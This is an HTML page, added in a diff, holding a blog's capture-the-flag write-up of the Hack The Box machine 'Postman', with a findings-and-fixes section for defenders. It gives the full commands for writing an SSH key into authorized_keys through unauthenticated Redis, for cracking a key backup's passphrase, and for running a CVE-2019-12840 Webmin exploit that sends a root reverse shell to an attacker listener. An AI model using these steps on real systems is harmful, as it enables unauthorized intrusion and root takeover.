@@ -1,0 +1,334 @@
+<!doctype html>
+<html lang="en" class="no-js theme-dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Postman — Anlen Jeban</title>
+<meta name="description" content="Unauthenticated Redis RDB key injection to SSH, a cracked RSA key backup in /opt, and Webmin 1.910 CVE-2019-12840 to root.">
+
+<link rel="canonical" href="https://an1en.github.io/writing/hackthebox-postman/">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Anlen Jeban">
+<meta property="og:title" content="Postman — Anlen Jeban">
+<meta property="og:description" content="Unauthenticated Redis RDB key injection to SSH, a cracked RSA key backup in /opt, and Webmin 1.910 CVE-2019-12840 to root.">
+<meta property="og:url" content="https://an1en.github.io/writing/hackthebox-postman/">
+<meta property="og:image" content="https://an1en.github.io/assets/img/og/hackthebox-postman.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Postman — Anlen Jeban">
+<meta name="twitter:description" content="Unauthenticated Redis RDB key injection to SSH, a cracked RSA key backup in /opt, and Webmin 1.910 CVE-2019-12840 to root.">
+<meta name="twitter:image" content="https://an1en.github.io/assets/img/og/hackthebox-postman.png">
+<meta name="twitter:site" content="@4n1En">
+<meta name="twitter:creator" content="@4n1En">
+<meta property="article:published_time" content="2026-12-10">
+
+<link rel="icon" href="../../favicon.svg?v=2" type="image/svg+xml">
+<link rel="icon" href="../../assets/img/favicon-32.png?v=2" sizes="32x32" type="image/png">
+<link rel="apple-touch-icon" href="../../assets/img/favicon-192.png?v=2">
+<link rel="preload" href="../../assets/fonts/source-serif-4-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/inter-var-latin.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/site.css">
+<script>document.documentElement.className=document.documentElement.className.replace('no-js','js');setTimeout(function(){document.documentElement.classList.add('is-ready')},1400);</script>
+</head>
+<body class="theme-dark case-page">
+<a class="skip-link" href="#main">Skip to content</a>
+<header class="site-header" data-header>
+  <div class="wrap header-inner">
+    <a class="wordmark" href="../../">ANLEN JEBAN</a>
+    <nav class="nav" aria-label="Primary">
+      <a href="../../writing/" aria-current="page">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+    </nav>
+    <a class="btn header-cta" href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+    <details class="menu">
+      <summary class="menu__summary">Menu</summary>
+      <div class="menu__panel">
+        <nav aria-label="Mobile">
+          <a href="../../writing/">Writeups</a>
+          <a href="../../projects/">Projects</a>
+          <a href="../../about/">About</a>
+          <a href="mailto:anlenjeban7@gmail.com">Get in touch</a>
+        </nav>
+      </div>
+    </details>
+  </div>
+</header>
+<main id="main">
+
+<article class="post">
+  <div class="post-shell wrap">
+    <header class="post-head" data-reveal>
+      <h1 class="post-title">Postman</h1>
+      <p class="post-deck">A retired Hack The Box Easy Linux machine that chains three misconfigurations into root: an unauthenticated Redis instance with a writable .ssh directory, an encrypted RSA key backup in /opt, and password reuse into Webmin 1.910.</p>
+      <div class="post-dateline">
+        <time datetime="2026-12-10">December 2026</time>
+        <span>Hack The Box</span>
+        <span>1h 15m</span>
+        <span class="post-dateline__result">Rooted · +450 XP</span>
+      </div>
+      <ul class="post-tags" aria-label="Tags"><li>hackthebox</li><li>linux</li><li>redis</li><li>ssh-key</li><li>webmin</li></ul>
+    </header>
+
+    <aside class="post-rail"><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-unauthenticated-redis-ssh-access">2. Unauthenticated Redis → SSH Access</a></li><li><a href="#3-lateral-movement-id-rsa-bak-matt">3. Lateral Movement — /opt/id_rsa.bak → Matt</a></li><li><a href="#4-privilege-escalation-webmin-1-910">4. Privilege Escalation — Webmin 1.910</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></aside>
+    <div class="post-content">
+      <section class="attack post-attack" data-attack aria-labelledby="attack-title">
+        <h2 id="attack-title">Path at a glance</h2>
+        <p class="attack__lead">7 stages, in order. Select one to see what it gave me and the command that produced it.</p>
+        <div class="attack__stages" role="tablist" aria-label="Attack stages">
+          <button class="attack__stage" type="button" role="tab" id="stage-1" aria-controls="panel-1" aria-selected="true" tabindex="0" data-stage>Nmap scan</button><button class="attack__stage" type="button" role="tab" id="stage-2" aria-controls="panel-2" aria-selected="false" tabindex="-1" data-stage>Redis info</button><button class="attack__stage" type="button" role="tab" id="stage-3" aria-controls="panel-3" aria-selected="false" tabindex="-1" data-stage>RDB key write</button><button class="attack__stage" type="button" role="tab" id="stage-4" aria-controls="panel-4" aria-selected="false" tabindex="-1" data-stage>/opt/id_rsa.bak</button><button class="attack__stage" type="button" role="tab" id="stage-5" aria-controls="panel-5" aria-selected="false" tabindex="-1" data-stage>ssh2john</button><button class="attack__stage" type="button" role="tab" id="stage-6" aria-controls="panel-6" aria-selected="false" tabindex="-1" data-stage>su Matt</button><button class="attack__stage" type="button" role="tab" id="stage-7" aria-controls="panel-7" aria-selected="false" tabindex="-1" data-stage>Webmin RCE</button>
+        </div>
+        <div class="attack__panel" role="tabpanel" id="panel-1" aria-labelledby="stage-1" data-stage-panel><div><h3>SSH, Apache, Redis, and Webmin</h3><p>A full TCP scan revealed OpenSSH 7.6p1 on 22, Apache 2.4.29 on 80, Redis 4.0.9 on 6379, and Webmin MiniServ 1.910 on 10000. Port 80 served a static personal page, putting Redis and Webmin at the top of the list.</p><p class="attack__gain">Gain: attack surface</p></div><pre><code>nmap -sV -T4 -Pn -p- -sC -A -oN enum.txt 10.129.2.1
+# 22/tcp    OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+# 80/tcp    Apache httpd 2.4.29 ((Ubuntu))
+# 6379/tcp  Redis key-value store 4.0.9
+# 10000/tcp MiniServ 1.910 (Webmin httpd)</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-2" aria-labelledby="stage-2" data-stage-panel hidden><div><h3>Unauthenticated Redis and writable .ssh</h3><p>Connecting with redis-cli required no password, and CONFIG SET dir /var/lib/redis/.ssh returned OK. That confirmed Redis could dump an RDB snapshot directly into the redis user’s SSH directory.</p><p class="attack__gain">Gain: arbitrary file write in /var/lib/redis/.ssh</p></div><pre><code>redis-cli -h 10.129.2.1
+10.129.2.1:6379&gt; info
+# redis_version:4.0.9
+10.129.2.1:6379&gt; CONFIG SET dir /var/lib/redis/.ssh
+# OK</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-3" aria-labelledby="stage-3" data-stage-panel hidden><div><h3>Public key injection via RDB save</h3><p>I generated an RSA keypair, padded the public key with blank lines so RDB metadata wouldn’t corrupt the line, pushed it to Redis, set dbfilename to authorized_keys, and saved. SSH logged straight in as redis.</p><p class="attack__gain">Gain: redis@Postman SSH shell</p></div><pre><code>ssh-keygen -t rsa -f redis_key
+(echo -e "\n\n"; cat redis_key.pub; echo -e "\n\n") &gt; key.txt
+cat key.txt | redis-cli -h 10.129.2.1 -x set ssh_key
+# config set dbfilename authorized_keys &amp;&amp; save
+ssh -i redis_key redis@10.129.2.1</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-4" aria-labelledby="stage-4" data-stage-panel hidden><div><h3>An encrypted RSA key backup in /opt</h3><p>Checking /home showed user Matt, and /opt held a world-readable id_rsa.bak protected with DES-EDE3-CBC encryption. I copied the key back to my host for offline cracking.</p><p class="attack__gain">Gain: Matt’s encrypted private key</p></div><pre><code>ls /home
+# Matt
+cat /opt/id_rsa.bak
+# -----BEGIN RSA PRIVATE KEY-----
+# Proc-Type: 4,ENCRYPTED</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-5" aria-labelledby="stage-5" data-stage-panel hidden><div><h3>Cracking the key passphrase offline</h3><p>ssh2john converted the private key into a crackable hash, and John the Ripper recovered the passphrase against rockyou.txt in under a second.</p><p class="attack__gain">Gain: passphrase computer2008</p></div><pre><code>ssh2john mat &gt; mat.txt
+john mat.txt --wordlist=/usr/share/wordlists/rockyou.txt
+# computer2008     (mat)</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-6" aria-labelledby="stage-6" data-stage-panel hidden><div><h3>Local password reuse to Matt</h3><p>Direct SSH access with the cracked key was rejected, so I tested the passphrase locally with su Matt from the redis shell. Password reuse worked and exposed user.txt.</p><p class="attack__gain">Gain: Matt@Postman &amp; user flag</p></div><pre><code>su Matt
+# Password: computer2008
+cat /home/Matt/user.txt</code></pre></div><div class="attack__panel" role="tabpanel" id="stage-7" aria-labelledby="stage-7" data-stage-panel hidden><div><h3>Webmin 1.910 CVE-2019-12840 to root</h3><p>Reusing Matt and computer2008 unlocked Webmin 1.910 on port 10000. Exploiting authenticated command injection in /package-updates/update.cgi returned a root reverse shell to Penelope.</p><p class="attack__gain">Gain: root@Postman &amp; root flag</p></div><pre><code>python3 CVE-2019-12840.py -u https://10.129.2.1 \
+  -U Matt -P computer2008 -lhost 10.10.15.154 -lport 4444
+# [+] New Reverse Shell =&gt; Postman root(0)</code></pre></div>
+      </section>
+
+      <details class="toc-mobile"><summary>Contents</summary><nav class="toc" aria-label="On this page"><h2>Contents</h2><ul><li><a href="#overview">Overview</a></li><li><a href="#1-recon">1. Recon</a></li><li><a href="#2-unauthenticated-redis-ssh-access">2. Unauthenticated Redis → SSH Access</a></li><li><a href="#3-lateral-movement-id-rsa-bak-matt">3. Lateral Movement — /opt/id_rsa.bak → Matt</a></li><li><a href="#4-privilege-escalation-webmin-1-910">4. Privilege Escalation — Webmin 1.910</a></li><li><a href="#5-machine-solved">5. Machine Solved</a></li><li><a href="#summary">Summary</a></li></ul></nav></details>
+
+      <div class="prose prose--intro">
+        <h2 id="overview">Overview</h2>
+<p>Postman is a retired Easy-rated Ubuntu Linux machine on Hack The Box (<code>10.129.2.1</code>). Every step relies on configuration hygiene rather than exotic memory corruption: an open Redis server that lets any client rewrite its dump path, a backup SSH key left in <code>/opt</code> with a dictionary passphrase, and the same password reused on an outdated Webmin panel running as <code>root</code>.</p>
+        <figure class="post-lead" data-reveal><img src="../../assets/img/writeups/postman-1.webp" alt="Full Nmap scan results against Hack The Box Postman showing ports 22, 80, 6379, and 10000." width="980" height="468" loading="eager" decoding="async"><figcaption>Nmap scan on Postman: OpenSSH on 22, Apache on 80, Redis on 6379, and Webmin on 10000.</figcaption></figure>
+      </div>
+
+      <div class="prose">
+<p>The attack chain follows four stages:</p>
+<ol>
+<li><strong>Unauthenticated Redis</strong> — Abusing <code>CONFIG SET</code> and <code>SAVE</code> to write an RSA public key into <code>/var/lib/redis/.ssh/authorized_keys</code></li>
+<li><strong>Offline Key Cracking</strong> — Extracting <code>/opt/id_rsa.bak</code> and cracking its passphrase with <code>ssh2john</code> and <code>john</code></li>
+<li><strong>Local Lateral Movement</strong> — Switching from <code>redis</code> to <code>Matt</code> via <code>su</code> using the recovered passphrase</li>
+<li><strong>Authenticated Webmin RCE</strong> — Reusing <code>Matt</code>’s credentials on Webmin 1.910 and exploiting <code>CVE-2019-12840</code> as <code>root</code></li>
+</ol>
+
+<h2 id="1-recon">1. Recon</h2>
+<p>A full TCP scan with version detection and default scripts identified four open services:</p>
+<pre><code class="language-bash">nmap -sV -T4 -Pn -p- -sC -A -oN enum.txt 10.129.2.1
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Port</th>
+<th>Service</th>
+<th>Version / Notes</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>22/tcp</td>
+<td>SSH</td>
+<td><code>OpenSSH 7.6p1 Ubuntu 4ubuntu0.3</code></td>
+</tr>
+<tr>
+<td>80/tcp</td>
+<td>HTTP</td>
+<td><code>Apache httpd 2.4.29 ((Ubuntu))</code> — “The Cyber Geek’s Personal Website”</td>
+</tr>
+<tr>
+<td>6379/tcp</td>
+<td>Redis</td>
+<td><code>Redis key-value store 4.0.9</code></td>
+</tr>
+<tr>
+<td>10000/tcp</td>
+<td>HTTP</td>
+<td><code>MiniServ 1.910 (Webmin httpd)</code></td>
+</tr>
+</tbody>
+</table>
+<p>Port 80 serves static content, whereas <strong>6379</strong> (Redis) and <strong>10000</strong> (Webmin) are management interfaces. Webmin needs valid credentials before we can interact with internal modules, making Redis the immediate starting point.</p>
+
+<h2 id="2-unauthenticated-redis-ssh-access">2. Unauthenticated Redis → SSH Access</h2>
+<p>Connecting directly with <code>redis-cli</code> confirms that authentication (<code>requirepass</code>) is disabled — running <code>info</code> succeeds without credentials and reports <code>redis_version:4.0.9</code>:</p>
+<pre><code class="language-bash">redis-cli -h 10.129.2.1
+10.129.2.1:6379&gt; info
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-2.webp" alt="redis-cli connecting to 10.129.2.1 without authentication and displaying redis_version 4.0.9." width="325" height="71" loading="lazy" decoding="async"><figcaption>Unauthenticated Redis 4.0.9 responds directly to the info command.</figcaption></figure>
+<p>Rather than a version-specific Redis CVE, this is an <strong>RDB persistence abuse</strong> path. Whenever an unauthenticated Redis instance can change its snapshot directory (<code>CONFIG SET dir</code>) and filename (<code>CONFIG SET dbfilename</code>), a client can write an arbitrary key value to disk. Checking <code>/var/lib/redis/.ssh</code> returns <code>OK</code>, confirming the directory exists and is writable by the Redis service account:</p>
+<figure><img src="../../assets/img/writeups/postman-3.webp" alt="Redis CONFIG SET dir /var/lib/redis/.ssh returning OK." width="594" height="81" loading="lazy" decoding="async"><figcaption>Redis accepts /var/lib/redis/.ssh as its snapshot output directory.</figcaption></figure>
+<p>Next, generate a fresh RSA keypair locally and pad the public key with blank lines before and after the key string. Those newlines isolate the <code>ssh-rsa</code> line from the binary RDB header and metadata written by Redis so <code>sshd</code> still parses it cleanly:</p>
+<pre><code class="language-bash">ssh-keygen -t rsa -f redis_key
+(echo -e "\n\n"; cat redis_key.pub; echo -e "\n\n") &gt; key.txt
+cat key.txt | redis-cli -h 10.129.2.1 -x set ssh_key
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-4.webp" alt="Generating an RSA SSH keypair named redis_key." width="649" height="344" loading="lazy" decoding="async"><figcaption>Generating a dedicated RSA keypair for the redis account.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/postman-5.webp" alt="Padding redis_key.pub with leading and trailing newlines into key.txt." width="603" height="63" loading="lazy" decoding="async"><figcaption>Padding the public key with blank lines so RDB headers do not break SSH parsing.</figcaption></figure>
+<figure><img src="../../assets/img/writeups/postman-6.webp" alt="Writing the padded public key into Redis key ssh_key using redis-cli -x." width="576" height="70" loading="lazy" decoding="async"><figcaption>Loading the padded public key into Redis memory via redis-cli -x.</figcaption></figure>
+<p>Inside <code>redis-cli</code>, point <code>dir</code> at <code>/var/lib/redis/.ssh</code>, set <code>dbfilename</code> to <code>authorized_keys</code>, and flush memory to disk with <code>save</code>:</p>
+<pre><code class="language-text">10.129.2.1:6379&gt; config set dir /var/lib/redis/.ssh
+OK
+10.129.2.1:6379&gt; config set dbfilename authorized_keys
+OK
+10.129.2.1:6379&gt; save
+OK
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-7.webp" alt="Configuring dir, dbfilename authorized_keys, and saving the RDB file to disk." width="1704" height="213" loading="lazy" decoding="async"><figcaption>Flushing the stored public key to /var/lib/redis/.ssh/authorized_keys.</figcaption></figure>
+<p>With the key written, SSH grants a shell as <code>redis@Postman</code>:</p>
+<pre><code class="language-bash">ssh -i redis_key redis@10.129.2.1
+</code></pre>
+
+<h2 id="3-lateral-movement-id-rsa-bak-matt">3. Lateral Movement — /opt/id_rsa.bak → Matt</h2>
+<p>Checking <code>/home</code> reveals a single user directory, <code>Matt</code>. Reviewing non-standard directories turns up a world-readable encrypted RSA private key backup at <code>/opt/id_rsa.bak</code>:</p>
+<figure><img src="../../assets/img/writeups/postman-8.webp" alt="Listing /home/Matt and reading the encrypted RSA private key backup in /opt/id_rsa.bak." width="567" height="591" loading="lazy" decoding="async"><figcaption>Encrypted RSA private key backup discovered in /opt/id_rsa.bak.</figcaption></figure>
+<p>Save the key locally as <code>mat</code>, convert it with <code>ssh2john</code>, and crack the passphrase offline against <code>rockyou.txt</code>:</p>
+<pre><code class="language-bash">ssh2john mat &gt; mat.txt
+john mat.txt --wordlist=/usr/share/wordlists/rockyou.txt
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-9.webp" alt="Cracking the encrypted SSH private key passphrase with ssh2john and John the Ripper." width="808" height="308" loading="lazy" decoding="async"><figcaption>ssh2john and John the Ripper recover the passphrase computer2008.</figcaption></figure>
+<p>Direct SSH login as <code>Matt</code> fails, but switching users locally from the <code>redis</code> shell succeeds — <code>Matt</code> reused the same passphrase (<code>computer2008</code>) as the account password:</p>
+<pre><code class="language-bash">su Matt
+# Password: computer2008
+cd ~ &amp;&amp; cat user.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-10.webp" alt="Reading user.txt as Matt@Postman with the flag redacted." width="299" height="109" loading="lazy" decoding="async"><figcaption>User flag captured from /home/Matt/user.txt (redacted).</figcaption></figure>
+
+<h2 id="4-privilege-escalation-webmin-1-910">4. Privilege Escalation — Webmin 1.910</h2>
+<p>Reusing <code>Matt</code> and <code>computer2008</code> against the <strong>Webmin</strong> portal on port <code>10000</code> (<code>https://10.129.2.1:10000</code>) logs in cleanly and confirms <strong>Webmin 1.910</strong>.</p>
+<p>Webmin <code>&lt;= 1.910</code> is vulnerable to <strong>CVE-2019-12840</strong>, an authenticated command injection flaw in the Package Updates module (<code>/package-updates/update.cgi</code>) via the <code>u</code> parameter. Because Webmin’s <code>miniserv.pl</code> daemon runs as <code>root</code>, authenticated RCE yields an immediate <code>root</code> shell.</p>
+<p>Start a listener on port <code>4444</code> and run the exploit against port <code>10000</code>:</p>
+<pre><code class="language-bash">python3 CVE-2019-12840.py -u https://10.129.2.1 -U Matt -P computer2008 -lhost 10.10.15.154 -lport 4444
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-11.webp" alt="Running CVE-2019-12840.py against Webmin 1.910 with Matt credentials." width="1693" height="435" loading="lazy" decoding="async"><figcaption>Triggering CVE-2019-12840 to obtain a session ID and send a Python reverse shell.</figcaption></figure>
+<p>Penelope catches the incoming reverse shell as <code>root(0)</code> inside <code>/usr/share/webmin/package-updates/</code>, giving direct access to <code>/root/root.txt</code>:</p>
+<pre><code class="language-bash">whoami
+# root
+cd ~ &amp;&amp; cat root.txt
+[redacted]
+</code></pre>
+<figure><img src="../../assets/img/writeups/postman-12.webp" alt="Penelope root reverse shell reading /root/root.txt with the flag redacted." width="956" height="224" loading="lazy" decoding="async"><figcaption>Interactive root shell caught in Penelope; root flag redacted.</figcaption></figure>
+
+<h2 id="5-machine-solved">5. Machine Solved</h2>
+<figure><img src="../../assets/img/writeups/postman-13.webp" alt="Hack The Box Postman solved screen showing rank #17896, pwn date 10 Dec 2026, and +450 XP." width="781" height="546" loading="lazy" decoding="async"><figcaption>Machine solved: 10 December 2026.</figcaption></figure>
+<table>
+<thead>
+<tr>
+<th>Detail</th>
+<th>Value</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Machine Rank</td>
+<td>#17896</td>
+</tr>
+<tr>
+<td>Pwn Date</td>
+<td>10 Dec 2026</td>
+</tr>
+<tr>
+<td>Machine State</td>
+<td>Retired</td>
+</tr>
+<tr>
+<td>XP Earned</td>
+<td>+450</td>
+</tr>
+</tbody>
+</table>
+
+<h2 id="summary">Summary</h2>
+<table>
+<thead>
+<tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>Outcome</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Service Discovery</td>
+<td>Full TCP <code>nmap</code> scan</td>
+<td>Found Redis 4.0.9 (6379) &amp; Webmin 1.910 (10000)</td>
+</tr>
+<tr>
+<td>Initial Access</td>
+<td>Redis <code>CONFIG SET</code> + <code>SAVE</code> to <code>authorized_keys</code></td>
+<td>SSH shell as <code>redis@Postman</code></td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td><code>ssh2john</code> + <code>john</code> on <code>/opt/id_rsa.bak</code></td>
+<td>Recovered passphrase <code>computer2008</code></td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>Local password reuse via <code>su Matt</code></td>
+<td><code>Matt@Postman</code> shell &amp; <code>user.txt</code></td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td>Webmin 1.910 <code>CVE-2019-12840</code></td>
+<td><code>root@Postman</code> shell &amp; <code>root.txt</code></td>
+</tr>
+</tbody>
+</table>
+      </div>
+
+      <section class="findings" aria-labelledby="findings-title">
+        <h2 id="findings-title">Findings and fixes.</h2>
+        <p class="findings__lead">What I would put in the client report: what broke, and what closes it.</p>
+        <div class="findings__grid">
+          <div><h3>What broke</h3><ul><li>Redis 4.0.9 listened on an external interface without authentication, allowing any remote client to invoke <code>CONFIG SET</code> and overwrite <code>/var/lib/redis/.ssh/authorized_keys</code>.</li><li>An encrypted SSH private key backup (<code>/opt/id_rsa.bak</code>) was stored in a world-readable directory and protected with a dictionary-crackable passphrase.</li><li>The user <code>Matt</code> reused the same weak password across the SSH key, the local Linux account, and the Webmin administration portal.</li><li>Webmin 1.910 was exposed on port 10000 while running an unpatched version vulnerable to authenticated root RCE (<code>CVE-2019-12840</code>).</li></ul></div>
+          <div><h3>What closes it</h3><ul><li>Bind Redis to <code>127.0.0.1</code>, enforce strong <code>requirepass</code> / ACL authentication, and disable or rename dangerous administrative commands such as <code>CONFIG</code> and <code>SAVE</code>.</li><li>Remove stale private key backups from shared directories, restrict key permissions to <code>0600</code> inside user-owned <code>0700</code> paths, and require high-entropy passphrases.</li><li>Enforce unique credentials per service and disallow password reuse between system accounts and web management panels.</li><li>Upgrade Webmin beyond <code>1.920</code> (to current supported releases) and restrict port 10000 behind a VPN or strict firewall allowlist.</li></ul></div>
+        </div>
+        <div class="lesson">
+          <h3>What I’d do differently</h3>
+          <p>After grabbing <code>/opt/id_rsa.bak</code> and cracking its passphrase, I initially tried logging straight into SSH as <code>Matt</code> and lost time troubleshooting why the key was rejected. Checking local password reuse via <code>su Matt</code> and testing the credentials on Webmin earlier would have closed the path in half the time.</p>
+        </div>
+        <p class="table-note">Flags are redacted. The full lab report is available on request.</p>
+      </section>
+
+      <a class="next-case" href="../hackthebox-jeeves/">
+        <div>
+          <p class="next-case__title">Jeeves</p>
+        </div>
+        <span class="next-case__arrow" aria-hidden="true">→</span>
+      </a>
+    </div>
+  </div>
+</article>
+
+</main>
+<footer class="site-footer">
+  <div class="wrap footer-grid">
+    <div>
+      <a class="footer-name" href="../../">Anlen Jeban</a>
+      <p>Red team and offensive security researcher. Chennai, India.</p>
+    </div>
+    <nav class="footer-nav" aria-label="Footer">
+      <a href="../../writing/">Writeups</a>
+      <a href="../../projects/">Projects</a>
+      <a href="../../about/">About</a>
+      <a href="../../feed.xml">RSS</a>
+      <a href="https://www.linkedin.com/in/an1en/">LinkedIn</a>
+      <a href="https://github.com/An1En">GitHub</a>
+      <a href="mailto:anlenjeban7@gmail.com">Email</a>
+    </nav>
+    <p class="footer-note">© 2026 Anlen Jeban. Built by hand. No trackers.</p>
+  </div>
+</footer>
+<script src="../../assets/js/site.js" defer></script>
+</body>
+</html>
